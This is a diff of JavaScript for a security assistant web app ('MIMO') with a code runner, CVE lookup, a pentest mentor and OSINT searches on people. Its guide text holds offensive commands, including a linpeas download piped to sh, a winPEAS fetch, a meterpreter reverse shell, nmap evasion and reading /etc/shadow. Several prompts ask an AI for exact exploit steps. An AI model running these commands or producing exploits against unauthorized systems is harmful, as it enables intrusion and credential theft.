+function swLang(l){curLang=l;document.querySelectorAll('.lbtn2').forEach(b=>b.classList.remove('on'));getId('lb-'+l)?.classList.add('on');loadSnips();const ce=getId('CE');if(!ce.value.trim()||ce.value.startsWith('//')){const d={python:'#!/usr/bin/env python3\n# MIMO Security Script\nprint("Hello, hacker!")',javascript:"// MIMO JS Script\nconsole.log('Hello, hacker!');",bash:'#!/bin/bash\necho "Hello, hacker!"',c:'#include <stdio.h>\nint main(){printf("Hello, hacker!\\n");return 0;}',cpp:'#include <iostream>\nint main(){std::cout<<"Hello, hacker!"<<std::endl;return 0;}',rust:'fn main(){println!("Hello, hacker!");}',go:'package main\nimport "fmt"\nfunc main(){fmt.Println("Hello, hacker!")}',powershell:'Write-Host "Hello, hacker!"',ruby:'puts "Hello, hacker!"',php:'<?php echo "Hello, hacker!\\n";',lua:'print("Hello, hacker!")',sql:'SELECT "Hello, hacker!" as message;'};ce.value=d[l]||`// ${l}\nprint("Hello, hacker!")`;}updG();}
+function loadSnips(){const sl=getId('snips'),ll=getId('libs'),snips=SNIPPETS[curLang]||{};sl.innerHTML=Object.keys(snips).map(n=>`<div class="snipit" onclick="loadSnip('${curLang}','${n.replace(/'/g,"\\'")}')">📄 ${n}</div>`).join('')||'<div style="font-family:\'JetBrains Mono\';font-size:.5rem;color:var(--dim);padding:5px 7px">No snippets yet</div>';if(ll)ll.textContent=(LANGS[curLang]?.libs||'Standard library').split(',').map(s=>'• '+s.trim()).join('\n');}
+function loadSnip(l,n){const s=SNIPPETS[l]?.[n];if(s){getId('CE').value=s;updG();}}
+function loadTpl(n){const t=TPLS[n];if(t){getId('CE').value=t;updG();}}
+function updG(){const v=getId('CE').value;const ln=v.split('\n').length;getId('gutter').innerHTML=Array.from({length:Math.max(ln,1)},(_,i)=>i+1).join('\n');}
+function updC(e){const ta=getId('CE');const v=ta.value.substring(0,ta.selectionStart);const ls=v.split('\n');getId('cpos').textContent=`Ln ${ls.length} Col ${ls[ls.length-1].length+1}`;}
+function tabKey(e){if(e.key==='Tab'){e.preventDefault();const ta=getId('CE'),s=ta.selectionStart,en=ta.selectionEnd;ta.value=ta.value.substring(0,s)+'    '+ta.value.substring(en);ta.selectionStart=ta.selectionEnd=s+4;updG();}}
+function dlCode(){const ext={python:'.py',javascript:'.js',bash:'.sh',c:'.c',cpp:'.cpp',rust:'.rs',go:'.go',powershell:'.ps1',ruby:'.rb',php:'.php',sql:'.sql',lua:'.lua'}[curLang]||'.txt';const b=new Blob([getId('CE').value],{type:'text/plain'});const a=document.createElement('a');a.href=URL.createObjectURL(b);a.download=`mimo_code${ext}`;a.click();}
+function swOut(tab,el){document.querySelectorAll('.otab').forEach(t=>t.classList.remove('on'));el.classList.add('on');['run','ai','libs'].forEach(t=>{const e=getId('o'+t);if(e)e.style.display=t===tab?'block':'none';});}
+function setOut(tab,txt,cls){const e=getId('o'+tab);if(e){e.textContent=txt;e.className='ocont'+(cls?' '+cls:'');}}
+async function runCode(){const code=getId('CE').value.trim();if(!code){setOut('run','// Nothing to run');return;}setOut('run','⏳ Running in WSL2 Kali…');try{const r=await fetch(`${E}/code/execute`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({code,language:curLang,distro:'kali-linux'})});const d=await r.json();if(d.error&&!d.output)setOut('run',`ERROR:\n${d.error}`,'err');else setOut('run',d.output||d.error||'(no output)');}catch{setOut('run','⚠ Extensions backend offline\n\nStart it: python mimo_extensions.py (port 8001)\n\nAlternatively run code in WSL2 directly: wsl -d kali-linux python3 yourfile.py','err');}}
+async function aiSecReview(){const c=getId('CE').value.trim();if(!c)return;swOut('ai',document.querySelectorAll('.otab')[1]);setOut('ai','⏳ MIMO reviewing for vulnerabilities…');const t=await aiOnce(`Security audit this ${curLang} code for: injection flaws, hardcoded secrets, unsafe functions, input validation issues, and security best practices. Give specific findings:\n\`\`\`${curLang}\n${c.slice(0,2000)}\n\`\`\``,'scripting');setOut('ai',t,'ai');}
+async function aiExplain(){const c=getId('CE').value.trim();if(!c)return;swOut('ai',document.querySelectorAll('.otab')[1]);setOut('ai','⏳ Explaining…');const t=await aiOnce(`Explain this ${curLang} code line by line, then explain its security/hacking relevance:\n\`\`\`${curLang}\n${c.slice(0,2000)}\n\`\`\``,'scripting');setOut('ai',t,'ai');}
+async function aiImprove(){const c=getId('CE').value.trim();if(!c)return;swOut('ai',document.querySelectorAll('.otab')[1]);setOut('ai','⏳ Optimizing…');const t=await aiOnce(`Optimize this ${curLang} code for security and performance. Show improved version:\n\`\`\`${curLang}\n${c.slice(0,2000)}\n\`\`\``,'scripting');setOut('ai',t,'ai');}
+async function aiDebug(){const c=getId('CE').value.trim();if(!c)return;swOut('ai',document.querySelectorAll('.otab')[1]);setOut('ai','⏳ Debugging…');const t=await aiOnce(`Debug this ${curLang} code. Find all bugs and provide the fixed version:\n\`\`\`${curLang}\n${c.slice(0,2000)}\n\`\`\``,'scripting');setOut('ai',t,'ai');}
+
+// ═══════════════════ CVE DATABASE ══════════════
+async function srchCVE(){const q=getId('cveq').value.trim();if(!q)return;rCVEList([{id:'Searching…',description:`NVD query: "${q}"`,cvss:0}]);
+try{const r=await fetch(`${E}/cve/search`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({query:q,max_results:15})});const d=await r.json();cveCache=d.results||[];rCVEList(cveCache);if(cveCache.length)setTimeout(()=>selCVE(0),80);}
+catch{const t=await aiOnce(`List CVEs related to: ${q}. Give CVE IDs, CVSS scores, affected systems, brief descriptions.`,'threat');rCVEList([{id:'AI Result',description:t,cvss:0,ai_only:true}]);}}
+async function qCVE(id){getId('cveq').value=id;showCVE({id,description:'Loading…',cvss:0});try{const r=await fetch(`${B}/threat-intel`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ioc:id,ioc_type:'cve'})});const d=await r.json();const i=d.intelligence||{};showCVE({id,description:i.description||'',cvss:i.cvss_v3||0,severity:i.severity||'',published:i.published||'',references:i.references||[],ai_analysis:d.ai_analysis||''});}catch{const t=await aiOnce(`Explain ${id}: CVSS score, what it is, affected systems, how to exploit, how to patch.`,'threat');showCVE({id,description:t,cvss:'?',ai_only:true});}}
+async function recentCVEs(){rCVEList([{id:'Loading…',description:'Fetching recent High/Critical CVEs from NVD…',cvss:0}]);try{const r=await fetch(`${E}/cve/recent?days=7`);const d=await r.json();cveCache=d.results||[];rCVEList(cveCache);}catch{const t=await aiOnce('List the most critical CVEs from the past 7 days with CVE IDs, CVSS scores, and affected systems.','threat');rCVEList([{id:'Recent CVEs (AI)',description:t,cvss:0,ai_only:true}]);}}
+function rCVEList(items){const l=getId('cvelist');l.innerHTML=items.map((c,i)=>{const s=c.cvss>=9?'sc':c.cvss>=7?'sh':c.cvss>=4?'sm':c.cvss>0?'sl2':'';return`<div class="cveitem${i===0?' on':''}" onclick="selCVE(${i})"><div style="display:flex;align-items:center;gap:5px"><div class="cveid">${c.id}</div>${s?`<span class="sev ${s}">${c.cvss>=9?'CRIT':c.cvss>=7?'HIGH':c.cvss>=4?'MED':'LOW'}</span>`:''}</div><div class="cvedesc">${c.description}</div></div>`;}).join('');}
+function selCVE(i){document.querySelectorAll('.cveitem').forEach((e,j)=>e.classList.toggle('on',i===j));if(cveCache[i])showCVE(cveCache[i]);}
+function showCVE(c){const sev=c.severity||(c.cvss>=9?'CRITICAL':c.cvss>=7?'HIGH':c.cvss>=4?'MEDIUM':c.cvss>0?'LOW':'N/A');const sc=sev==='CRITICAL'?'var(--r)':sev==='HIGH'?'var(--o)':sev==='MEDIUM'?'var(--gold)':'var(--c)';getId('cveid-lbl').textContent=c.id;const cs=getId('cvescore');cs.textContent=c.cvss||'?';cs.style.color=sc;
+getId('cvedetail').innerHTML=`<div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;margin-bottom:12px"><span class="sev ${sev==='CRITICAL'?'sc':sev==='HIGH'?'sh':sev==='MEDIUM'?'sm':'sl2'}" style="font-size:.62rem;padding:3px 8px">${sev}</span><span style="font-family:'JetBrains Mono';font-size:.58rem;color:var(--dim)">CVSS ${c.cvss||'?'} · ${c.id}${c.published?' · '+c.published:''}</span></div><p style="font-size:.8rem;line-height:1.68;margin-bottom:12px">${c.description||'No description'}</p>${c.references?.length?`<div style="margin-bottom:12px">${c.references.map(r=>`<a href="${r}" target="_blank" class="tag tc" style="text-decoration:none">${r.slice(0,55)}…</a>`).join('')}</div>`:''}<div style="display:flex;gap:6px;flex-wrap:wrap;margin-bottom:12px"><button class="btn r" onclick="cveExploit('${c.id}')">🎯 Exploit Analysis</button><button class="btn o" onclick="cvePatch('${c.id}')">🩹 Patch Guide</button><button class="btn c" onclick="cveDetect('${c.id}')">🔍 Detection Rules</button><button class="btn" onclick="document.getElementById('cti').value='Deep dive on ${c.id}: explain the vulnerability, exact exploit, detection, and patch';nav('home',getId('nav-home'));sendChat()">💬 Ask MIMO</button></div>${c.ai_analysis?`<div class="gbox gtip md">${rMd(c.ai_analysis)}</div>`:'<div id="cve-ai"></div>'}`;}
+async function cveExploit(id){const a=getId('cve-ai')||getId('cvedetail').lastElementChild;if(a)a.innerHTML='<div class="gbox gwarn">⏳ Generating exploit analysis…</div>';const t=await aiOnce(`For ${id}: exact exploitation steps, Metasploit module path, manual exploit commands, affected versions, and MITRE ATT&CK technique. Pentest context.`,'threat');if(a)a.innerHTML=`<div class="gbox gdang md"><div class="glbl" style="color:var(--r)">◈ EXPLOIT ANALYSIS</div>${rMd(t)}</div>`;}
+async function cvePatch(id){const a=getId('cve-ai')||getId('cvedetail').lastElementChild;const t=await aiOnce(`For ${id}: complete remediation — patch version, configuration fixes, workarounds if no patch, verification commands.`,'threat');if(a)a.innerHTML=`<div class="gbox gtip md"><div class="glbl" style="color:var(--g)">◈ PATCH GUIDE</div>${rMd(t)}</div>`;}
+async function cveDetect(id){const a=getId('cve-ai')||getId('cvedetail').lastElementChild;const t=await aiOnce(`For ${id}: write a Snort/Suricata IDS rule, a YARA rule, a Sigma SIEM rule, and describe log indicators to search for.`,'threat');if(a)a.innerHTML=`<div class="gbox ginfo md"><div class="glbl" style="color:var(--c)">◈ DETECTION RULES</div>${rMd(t)}</div>`;}
+
+// ═══════════════════ PENTEST MENTOR ════════════
+const PT=[
+  {id:'recon',i:'🗺',l:'Recon & Footprinting',h:'WHOIS·DNS·Shodan·Dorks',
+   g:[{t:'info',l:'PHASE 1: RECON',txt:'Recon is everything. Passive intel before touching the target.\nTools: WHOIS, dig, crt.sh, Shodan, Google dorks, theHarvester, LinkedIn, GitHub'},{t:'tip',l:'METHODOLOGY',txt:'1. Google: site:target.com filetype:pdf\n2. WHOIS: whois target.com\n3. DNS: dig any target.com\n4. Subdomains: crt.sh/?q=%.target.com\n5. Shodan: org:"Target Company"\n6. GitHub: org:target password OR secret'},{t:'warn',l:'LEGAL',txt:'Passive OSINT on public info is legal. Active scanning (nmap, nikto) requires written authorization. Document everything.'}],
+   ins:[{ph:'Target domain or IP',id:'pt-recon-t'},{type:'sel',id:'pt-recon-s',opts:['Domain','IP','Company']}],btn:'🔍 Run Recon',fn:'ptRecon'},
+  {id:'portscan',i:'📡',l:'Port Scanner',h:'Nmap via WSL2 Kali',
+   g:[{t:'info',l:'NMAP FLAGS',txt:'-sV: service versions\n-sC: default scripts\n-A: OS+scripts+traceroute\n-p-: all 65535 ports\n-T4: fast\n-T2: stealthy\n--open: open only\n--script vuln: vulnerability scripts'},{t:'tip',l:'KEY PORTS',txt:'22→SSH default creds | 23→Telnet | 445→SMB/EternalBlue | 3389→RDP/BlueKeep\n6379→Redis no-auth | 8080→Jenkins RCE | 27017→MongoDB open | 9200→Elasticsearch'},{t:'warn',l:'EVASION',txt:'SYN scan: -sS\nFragment: -f\nDecoys: -D RND:5\nSlow: --scan-delay 2s\nIDLE scan: -sI zombie_ip'}],
+   ins:[{ph:'Target IP / hostname',id:'pt-scan-t'},{type:'sel',id:'pt-scan-s',opts:['quick (-T4 -F)','full version (-sV)','vuln scripts','stealth (-sS -T2)','all ports (-p-)','web only']}],btn:'▶ Run Nmap',fn:'ptNmap',auth:true},
+  {id:'scan_analyze',i:'🎯',l:'Analyze Scan Results',h:'Paste output → exploit recommendations',
+   g:[{t:'info',l:'AI SCAN ANALYSIS',txt:'Paste any scan output — Nmap, Nikto, Masscan, Nessus. MIMO identifies each service, maps it to known CVEs, and provides specific exploit commands with priority ranking.'},{t:'tip',l:'WHAT TO PASTE',txt:'Full nmap -sV output works best. Include service versions for accurate CVE matching. More detail = better recommendations.'}],
+   ins:[{ph:'Paste Nmap or scan output here…',id:'pt-scan-out',big:true}],btn:'🎯 Recommend Exploits',fn:'doScanAnalyze'},
+  {id:'webapp',i:'🌐',l:'Web App Testing',h:'OWASP·SQLi·XSS·IDOR·JWT',
+   g:[{t:'info',l:'OWASP APPROACH',txt:'Map all endpoints → test every input → check authentication → verify authorization on all resources → test business logic → check for secrets in JS files'},{t:'tip',l:'QUICK WINS',txt:'• /robots.txt /.env /.git/config /phpinfo.php\n• Check JS for API keys: grep -r "api_key" *.js\n• JWT: decode at jwt.io, try alg:none\n• IDOR: change id=1 in API calls'},{t:'dang',l:'HIGH IMPACT',txt:'SQLi in login → auth bypass | File upload → RCE | IDOR → account takeover\nJWT alg:none → admin | SSRF → internal network | XXE → file read'}],
+   ins:[{ph:'Target URL (https://target.com)',id:'pt-web-t'},{type:'sel',id:'pt-web-s',opts:['SQLi','XSS','IDOR','SSRF','File Upload','JWT Bypass','Auth Bypass','Full Checklist']}],btn:'🤖 Get Attack Guide',fn:'ptWeb',auth:true},
+  {id:'privesc',i:'⬆',l:'Privilege Escalation',h:'Linux·Windows·sudo·SUID',
+   g:[{t:'info',l:'LINUX PRIVESC',txt:'sudo -l → sudo rights\nfind / -perm -4000 2>/dev/null → SUID binaries\ncrontab -l + /etc/crontab → cron jobs\nid;groups → docker/lxd group?\nls -la /etc/passwd → writable?'},{t:'tip',l:'WINDOWS PRIVESC',txt:'whoami /priv → SeImpersonatePrivilege → Potato\nreg query AlwaysInstallElevated\nsc qc → service perms\ncmdkey /list → stored creds\nGet-WmiObject Win32_Service → unquoted paths'},{t:'warn',l:'TOOLS',txt:'Linux: curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh\nWindows: Invoke-WebRequest http://ip/winPEAS.exe -OutFile wP.exe; .\\wP.exe'}],
+   ins:[{ph:'OS + user context (e.g. "linux, www-data")',id:'pt-priv-t'}],btn:'🤖 Get Privesc Guide',fn:'ptPrivesc'},
+  {id:'exploit',i:'💉',l:'Exploitation Guide',h:'Metasploit·Manual·CVE exploits',
+   g:[{t:'dang',l:'AUTHORIZATION REQUIRED',txt:'Exploitation causes direct system impact. This is a crime without written consent. Confirm scope. Log all actions with timestamps.'},{t:'info',l:'METASPLOIT FLOW',txt:'1. msfconsole\n2. search <vuln>\n3. use <module>\n4. show options\n5. set RHOSTS <target>\n6. set LHOST <your-ip>\n7. set payload windows/meterpreter/reverse_tcp\n8. exploit'},{t:'tip',l:'POST-EXPLOIT',txt:'First: whoami / id / uname -a / ipconfig\nThen: cat /etc/shadow, find credentials, look for .env files, SSH keys, SAM database, browser creds'}],
+   ins:[{ph:'CVE ID or vulnerability name',id:'pt-exp-cve'},{ph:'Target IP',id:'pt-exp-ip'}],btn:'🤖 Exploit Guide',fn:'ptExploit'},
+  {id:'report',i:'📋',l:'Write Pentest Report',h:'Professional AI-generated',
+   g:[{t:'info',l:'REPORT STRUCTURE',txt:'1. Executive Summary\n2. Scope + Methodology\n3. Findings (each: CVSS, PoC, Impact, Fix)\n4. Risk Matrix\n5. Remediation Priority\n6. Appendices'},{t:'tip',l:'CVSS SCORES',txt:'Critical: 9.0-10.0 · High: 7.0-8.9\nMedium: 4.0-6.9 · Low: 0.1-3.9\nAlways include CVSS:3.1 vector string'}],
+   ins:[{ph:'Client / Target name',id:'pt-rpt-c'},{ph:'Findings list (one per line)',id:'pt-rpt-f',big:true}],btn:'🤖 Generate Report',fn:'ptReport'},
+];
+
+function renderPT(){const l=getId('ptlist');l.innerHTML=PT.map((t,i)=>`<div class="pttool${i===0?' on':''}" id="ptb-${t.id}" onclick="selPT('${t.id}',this)"><div style="font-size:.88rem;flex-shrink:0">${t.i}</div><div><div class="ptlbl">${t.l}</div><div class="pthint">${t.h}</div></div></div>`).join('');renderPTMain('recon');}
+function selPT(id,el){document.querySelectorAll('.pttool').forEach(b=>b.classList.remove('on'));el.classList.add('on');renderPTMain(id);}
+function renderPTMain(id){const t=PT.find(x=>x.id===id);if(!t)return;const m=getId('ptmain');const gh=t.g.map(g=>`<div class="gbox g${g.t==='dang'?'dang':g.t}"><div class="glbl" style="color:${g.t==='info'?'var(--c)':g.t==='tip'?'var(--g)':g.t==='warn'?'var(--o)':'var(--r)'}">${g.l}</div><div style="white-space:pre-line">${g.txt}</div></div>`).join('');
+const ih=t.ins.map(i=>i.type==='sel'?`<select class="sel" id="${i.id}">${i.opts.map(o=>`<option>${o}</option>`).join('')}</select>`:i.big?`<textarea class="inp" id="${i.id}" rows="4" placeholder="${i.ph}" style="resize:vertical;line-height:1.5"></textarea>`:`<input class="inp" id="${i.id}" placeholder="${i.ph}">`).join('');
+const ah=t.auth?`<label style="display:flex;align-items:center;gap:5px;font-family:'JetBrains Mono';font-size:.52rem;color:var(--dim)"><input type="checkbox" id="pta-${id}" style="accent-color:var(--r)"> ⚠ Written authorization confirmed</label>`:'';
+m.innerHTML=`<div class="sec-h"><div class="sh-t">${t.i} ${t.l}</div><button class="btn c" style="margin-left:auto;font-size:.5rem;padding:3px 8px" onclick="askMIMO('${t.l}')">💬 Ask MIMO</button></div><div class="gscroll" id="ptg-${id}">${gh}<div id="ptr-${id}" style="display:none;flex-direction:column;gap:5px"></div></div><div class="ptws"><div class="row" style="flex-wrap:wrap;gap:5px">${ih}</div>${ah}<div class="row"><button class="btn r" onclick="${t.fn}()">${t.btn}</button><span id="pts-${id}" style="font-family:'JetBrains Mono';font-size:.54rem;color:var(--dim)"></span></div></div>`;}
+function setPts(id,txt,col){const e=getId('pts-'+id);if(e){e.textContent=txt;e.style.color=col||'var(--o)';}}
+function showPTR(id,html){const r=getId('ptr-'+id);if(r){r.style.display='flex';r.innerHTML=html;}}
+function askMIMO(topic){nav('home',getId('nav-home'));getId('cti').value=`Pentest mentor: teach me ${topic}. Give methodology, tools, exact commands, and pro tips.`;sendChat();}
+
+async function ptRecon(){const t=getId('pt-recon-t')?.value.trim();if(!t){alert('Enter target');return;}setPts('recon','⏳ Running…');try{const r=await fetch(`${B}/osint/investigate`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target:t,target_type:t.match(/^\d/)?'ip':'domain'})});const d=await r.json();let h=`<div class="gbox gtip md">${rMd(d.ai_analysis||'')}</div>`;if(d.data?.subdomains?.length)h+=`<div class="gbox ginfo">Subdomains: ${d.data.subdomains.slice(0,10).map(s=>`<span class="tag tg">${s}</span>`).join('')}</div>`;if(d.data?.tech?.length)h+=`<div class="gbox ginfo">Tech: ${d.data.tech.map(t=>`<span class="tag tc">${t}</span>`).join('')}</div>`;showPTR('recon',h);setPts('recon','✓ Done','var(--g)');}catch{setPts('recon','⚠ Offline','var(--r)');}}
+async function ptNmap(){const auth=getId('pta-portscan')?.checked;if(!auth){alert('Check authorization box');return;}const t=getId('pt-scan-t')?.value.trim();if(!t){alert('Enter target');return;}setPts('portscan','⏳ Scanning…');try{const r=await fetch(`${B}/scan/nmap`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target:t,scan_type:getId('pt-scan-s')?.value.split(' ')[0]||'quick',authorized:true})});const d=await r.json();let h=`<div class="gbox ginfo"><pre style="font-size:.62rem;color:var(--g);white-space:pre-wrap">${(d.raw||'').slice(0,800)}</pre></div>`;try{const rx=await fetch(`${E}/scan/analyze`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({scan_output:d.raw||''})});const recs=await rx.json();if(recs.recommendations?.length){h+=`<div class="gbox gdang"><div class="glbl" style="color:var(--r)">🎯 ${recs.recommendations.length} EXPLOITABLE SERVICES</div>`;recs.recommendations.forEach(rec=>{h+=`<div class="exploitcard"><div class="ec-p">${rec.port}/tcp — ${rec.service}</div>${rec.exploits?.map(e=>`<div class="ec-e"><div class="ec-n">${e.name} <span class="sev ${e.severity==='CRITICAL'?'sc':'sh'}">${e.severity}</span></div><div class="ec-t">${e.tool}</div></div>`).join('')||''}</div>`;});h+=`</div>`;}}catch{}if(d.ai_analysis)h+=`<div class="gbox gtip md"><div class="glbl">◈ MIMO ANALYSIS</div>${rMd(d.ai_analysis)}</div>`;showPTR('portscan',h);setPts('portscan','✓ Done','var(--g)');}catch{setPts('portscan','⚠ Offline','var(--r)');}}
+async function doScanAnalyze(){const out=getId('pt-scan-out')?.value.trim();if(!out){alert('Paste scan output');return;}setPts('scan_analyze','⏳ Analyzing…');let h='';try{const r=await fetch(`${E}/scan/analyze`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({scan_output:out,authorized:true})});const d=await r.json();if(d.recommendations?.length){h=`<div class="gbox gdang"><div class="glbl" style="color:var(--r)">🎯 ${d.recommendations.length} EXPLOITABLE SERVICES FOUND</div>`;d.recommendations.forEach(rec=>{h+=`<div class="exploitcard"><div class="ec-p">${rec.port}/tcp — <span style="color:var(--c)">${rec.service}</span>${rec.version?` <span style="color:var(--dim);font-size:.52rem">${rec.version}</span>`:''}</div>${rec.exploits?.map(e=>`<div class="ec-e"><div class="ec-n">${e.name}${e.cve&&e.cve!=='N/A'?' <span class="tag tr">'+e.cve+'</span>':''} <span class="sev ${e.severity==='CRITICAL'?'sc':'sh'}">${e.severity}</span></div><div class="ec-t">${e.tool}</div>${e.notes?`<div style="font-family:'JetBrains Mono';font-size:.5rem;color:var(--dim);margin-top:2px">${e.notes}</div>`:''}</div>`).join('')||''}</div>`;});h+=`</div>`;}}catch{}const ai=await aiOnce(`Analyze this scan and recommend exploits with exact commands:\n${out.slice(0,2000)}`,'pentest');h+=`<div class="gbox gtip md"><div class="glbl">◈ MIMO MENTOR</div>${rMd(ai)}</div>`;showPTR('scan_analyze',h);setPts('scan_analyze','✓ Done','var(--g)');}
+async function ptWeb(){const auth=getId('pta-webapp')?.checked;if(!auth){alert('Check authorization');return;}const url=getId('pt-web-t')?.value.trim();if(!url){alert('Enter URL');return;}const type=getId('pt-web-s')?.value;setPts('webapp','⏳ Building guide…');const t=await aiOnce(`Web penetration test guide for: ${url}\nType: ${type}\nGive specific payloads, exact curl/Burp commands, what responses indicate vulnerability, CVSS impact.`,'web');showPTR('webapp',`<div class="gbox ginfo md">${rMd(t)}</div>`);setPts('webapp','✓ Done','var(--g)');}
+async function ptPrivesc(){const ctx=getId('pt-priv-t')?.value.trim()||'linux, standard user';setPts('privesc','⏳ Generating…');const t=await aiOnce(`Privilege escalation guide for: ${ctx}\nPrioritized checklist with exact commands. Start with automated tools, then manual.`,'pentest');showPTR('privesc',`<div class="gbox gwarn md">${rMd(t)}</div>`);setPts('privesc','✓ Done','var(--g)');}
+async function ptExploit(){const cve=getId('pt-exp-cve')?.value.trim(),ip=getId('pt-exp-ip')?.value.trim();setPts('exploit','⏳ Building guide…');const t=await aiOnce(`Exploitation guide for ${cve||'this vulnerability'} on ${ip||'target'}\nExact Metasploit commands, manual steps, payload selection, first post-exploitation steps. Authorized pentest.`,'pentest');showPTR('exploit',`<div class="gbox gdang md">${rMd(t)}</div>`);setPts('exploit','✓ Done','var(--g)');}
+async function ptReport(){const c=getId('pt-rpt-c')?.value.trim(),f=getId('pt-rpt-f')?.value.trim();if(!f){alert('Enter findings');return;}setPts('report','⏳ Writing…');const t=await aiOnce(`Professional pentest report:\nClient: ${c||'Confidential'}\nFindings:\n${f}\n\nInclude Executive Summary, Risk Matrix, each finding with CVSS vector + PoC + remediation, Conclusion.`,'pentest');showPTR('report',`<div class="gbox ginfo md" style="max-height:380px;overflow-y:auto">${rMd(t)}</div><button class="btn" style="margin-top:7px" onclick="navigator.clipboard.writeText('${t.replace(/'/g,"\\'")}').then(()=>alert('Copied!'))">📋 Copy</button>`);setPts('report','✓ Done','var(--g)');}
+
+// ═══════════════════ OSINT ════════════════════
+const OST=[{id:'ip',i:'📍',l:'IP Address',h:'Geo·Ports·Threat Intel'},{id:'email',i:'📧',l:'Email',h:'Breach·Domain·Owner'},{id:'username',i:'👤',l:'Username',h:'20+ platforms'},{id:'domain',i:'🌐',l:'Domain',h:'WHOIS·DNS·Subdomains'},{id:'phone',i:'📱',l:'Phone Number',h:'Country·Carrier·Links'},{id:'hash',i:'🦠',l:'File Hash',h:'VirusTotal·70+ AV'},{id:'cve',i:'🔴',l:'CVE Lookup',h:'NVD·CVSS·Exploit'}];
+function renderOsint(){const l=getId('osintlist');l.innerHTML=`<div class="sec-h" style="padding:8px 11px"><div class="sh-t">🔍 OSINT</div></div>`+OST.map((t,i)=>`<div class="pttool${i===0?' on':''}" id="osb-${t.id}" onclick="selOsint('${t.id}',this)"><div style="font-size:.88rem;flex-shrink:0">${t.i}</div><div><div class="ptlbl">${t.l}</div><div class="pthint">${t.h}</div></div></div>`).join('');renderOsintMain('ip');}
+function selOsint(id,el){document.querySelectorAll('[id^="osb-"]').forEach(b=>b.classList.remove('on'));el.classList.add('on');renderOsintMain(id);}
+function renderOsintMain(type){const m=getId('osintmain');const ph={ip:'IP Address (e.g. 8.8.8.8)',email:'Email address',username:'Username (e.g. johndoe)',domain:'Domain (e.g. example.com)',phone:'Phone with country code (+1 555…)',hash:'MD5 / SHA1 / SHA256 hash',cve:'CVE ID (e.g. CVE-2021-44228)'}[type];m.innerHTML=`<div class="sec-h"><div class="sh-t">${OST.find(t=>t.id===type)?.i} ${OST.find(t=>t.id===type)?.l}</div></div><div style="flex:1;overflow-y:auto;padding:12px 14px;display:flex;flex-direction:column;gap:7px;scrollbar-width:thin;scrollbar-color:var(--dim) transparent;" id="osig-${type}"><div class="gbox ginfo"><div class="glbl" style="color:var(--c)">◈ HOW TO USE</div>Enter the target below and click Investigate. MIMO gathers all available public intelligence and provides analysis with next steps.</div></div><div class="ptws"><div class="row"><input class="inp" id="ot-t" placeholder="${ph||'Target'}"><button class="btn r" onclick="runOsint('${type}')">🔍 Investigate</button></div><div id="ost" style="font-family:'JetBrains Mono';font-size:.54rem;color:var(--dim);margin-top:3px"></div></div>`;}
+async function runOsint(type){const t=getId('ot-t')?.value.trim();if(!t){alert('Enter a target');return;}const st=getId('ost');if(st)st.textContent=`⏳ Investigating ${t}…`;try{let d;if(type==='cve'){const r=await fetch(`${B}/threat-intel`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ioc:t.toUpperCase(),ioc_type:'cve'})});d=await r.json();const i=d.intelligence||{};renderOsintR({type:'cve',data:i,ai_analysis:d.ai_analysis,target:t});}else{const r=await fetch(`${B}/osint/investigate`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target:t,target_type:type})});d=await r.json();renderOsintR(d);}if(st)st.textContent='✓ Done';if(d.ai_analysis)mimoSpeak(d.ai_analysis.slice(0,200));}catch{if(st)st.textContent='⚠ Offline';const txt=await aiOnce(`OSINT on this ${type}: ${t}. Provide public intelligence and security analysis.`,'osint');renderOsintR({type,target:t,ai_analysis:txt});}}
+function renderOsintR(d){const g=document.querySelector('[id^="osig-"]');if(!g)return;const data=d.data||{};let h='';if(d.type==='ip'&&data.geo){const geo=data.geo;h=`<div class="card"><div class="card-h">📍 ${d.target}</div><div class="card-b"><span class="tag tc">${geo.city||'?'}, ${geo.region||'?'}, ${geo.country||'?'}</span><span class="tag tg">ISP: ${geo.isp||'?'}</span><span class="tag tw">ORG: ${geo.org||'?'}</span>${geo.lat?`<span class="tag tp">🌐 ${geo.lat},${geo.lon}</span>`:''}${data.ports?.length?`<br><br><strong>Open ports:</strong><br>${data.ports.map(p=>`<span class="tag tr">${p.port}${p.banner?' · '+p.banner.slice(0,25):''}</span>`).join('')}`:''}</div></div>`;}
+else if(d.type==='username'&&data.found){h=`<div class="card"><div class="card-h">👤 ${d.target} — ${data.found.length} found</div><div style="display:grid;grid-template-columns:repeat(3,1fr);gap:3px;padding:7px">${data.found.map(f=>`<a href="${f.url}" target="_blank" class="tag tc" style="text-decoration:none;text-align:center">${f.platform}</a>`).join('')}</div></div>`;}
+else if(d.type==='email'){h=`<div class="card"><div class="card-h">📧 ${d.target}</div><div class="card-b"><span class="tag ${data.valid?'tg':'tr'}">${data.valid?'✓ Valid':'Invalid'}</span>${data.breaches?.length?`<span class="tag tr">⚠ ${data.breaches.length} breaches</span><br>${data.breaches.map(b=>`<span class="tag tr">${b}</span>`).join('')}`:'<span class="tag tg">✓ Clean</span>'}${data.domain_info?.disposable?'<span class="tag to">⚠ Disposable</span>':''}</div></div>`;}
+else if(d.type==='domain'){h=`<div class="card"><div class="card-h">🌐 ${d.target}</div><div class="card-b">${data.tech?.map(t=>`<span class="tag tc">${t}</span>`).join('')||''}${data.subdomains?.length?`<br><br>Subdomains:<br>${data.subdomains.slice(0,12).map(s=>`<span class="tag tg">${s}</span>`).join('')}`:''}</div></div>`;}
+else if(d.type==='phone'){h=`<div class="card"><div class="card-h">📱 ${d.target}</div><div class="card-b"><span class="tag ${data.valid?'tg':'to'}">${data.valid?'✓ Valid':'Unconfirmed'}</span>${data.country?`<span class="tag tc">${data.country}</span>`:''}${data.carrier?`<span class="tag tw">${data.carrier}</span>`:''}${data.lookup_urls?.map(u=>`<a href="${u.url}" target="_blank" class="tag tc" style="text-decoration:none">${u.name} →</a>`).join('')||''}</div></div>`;}
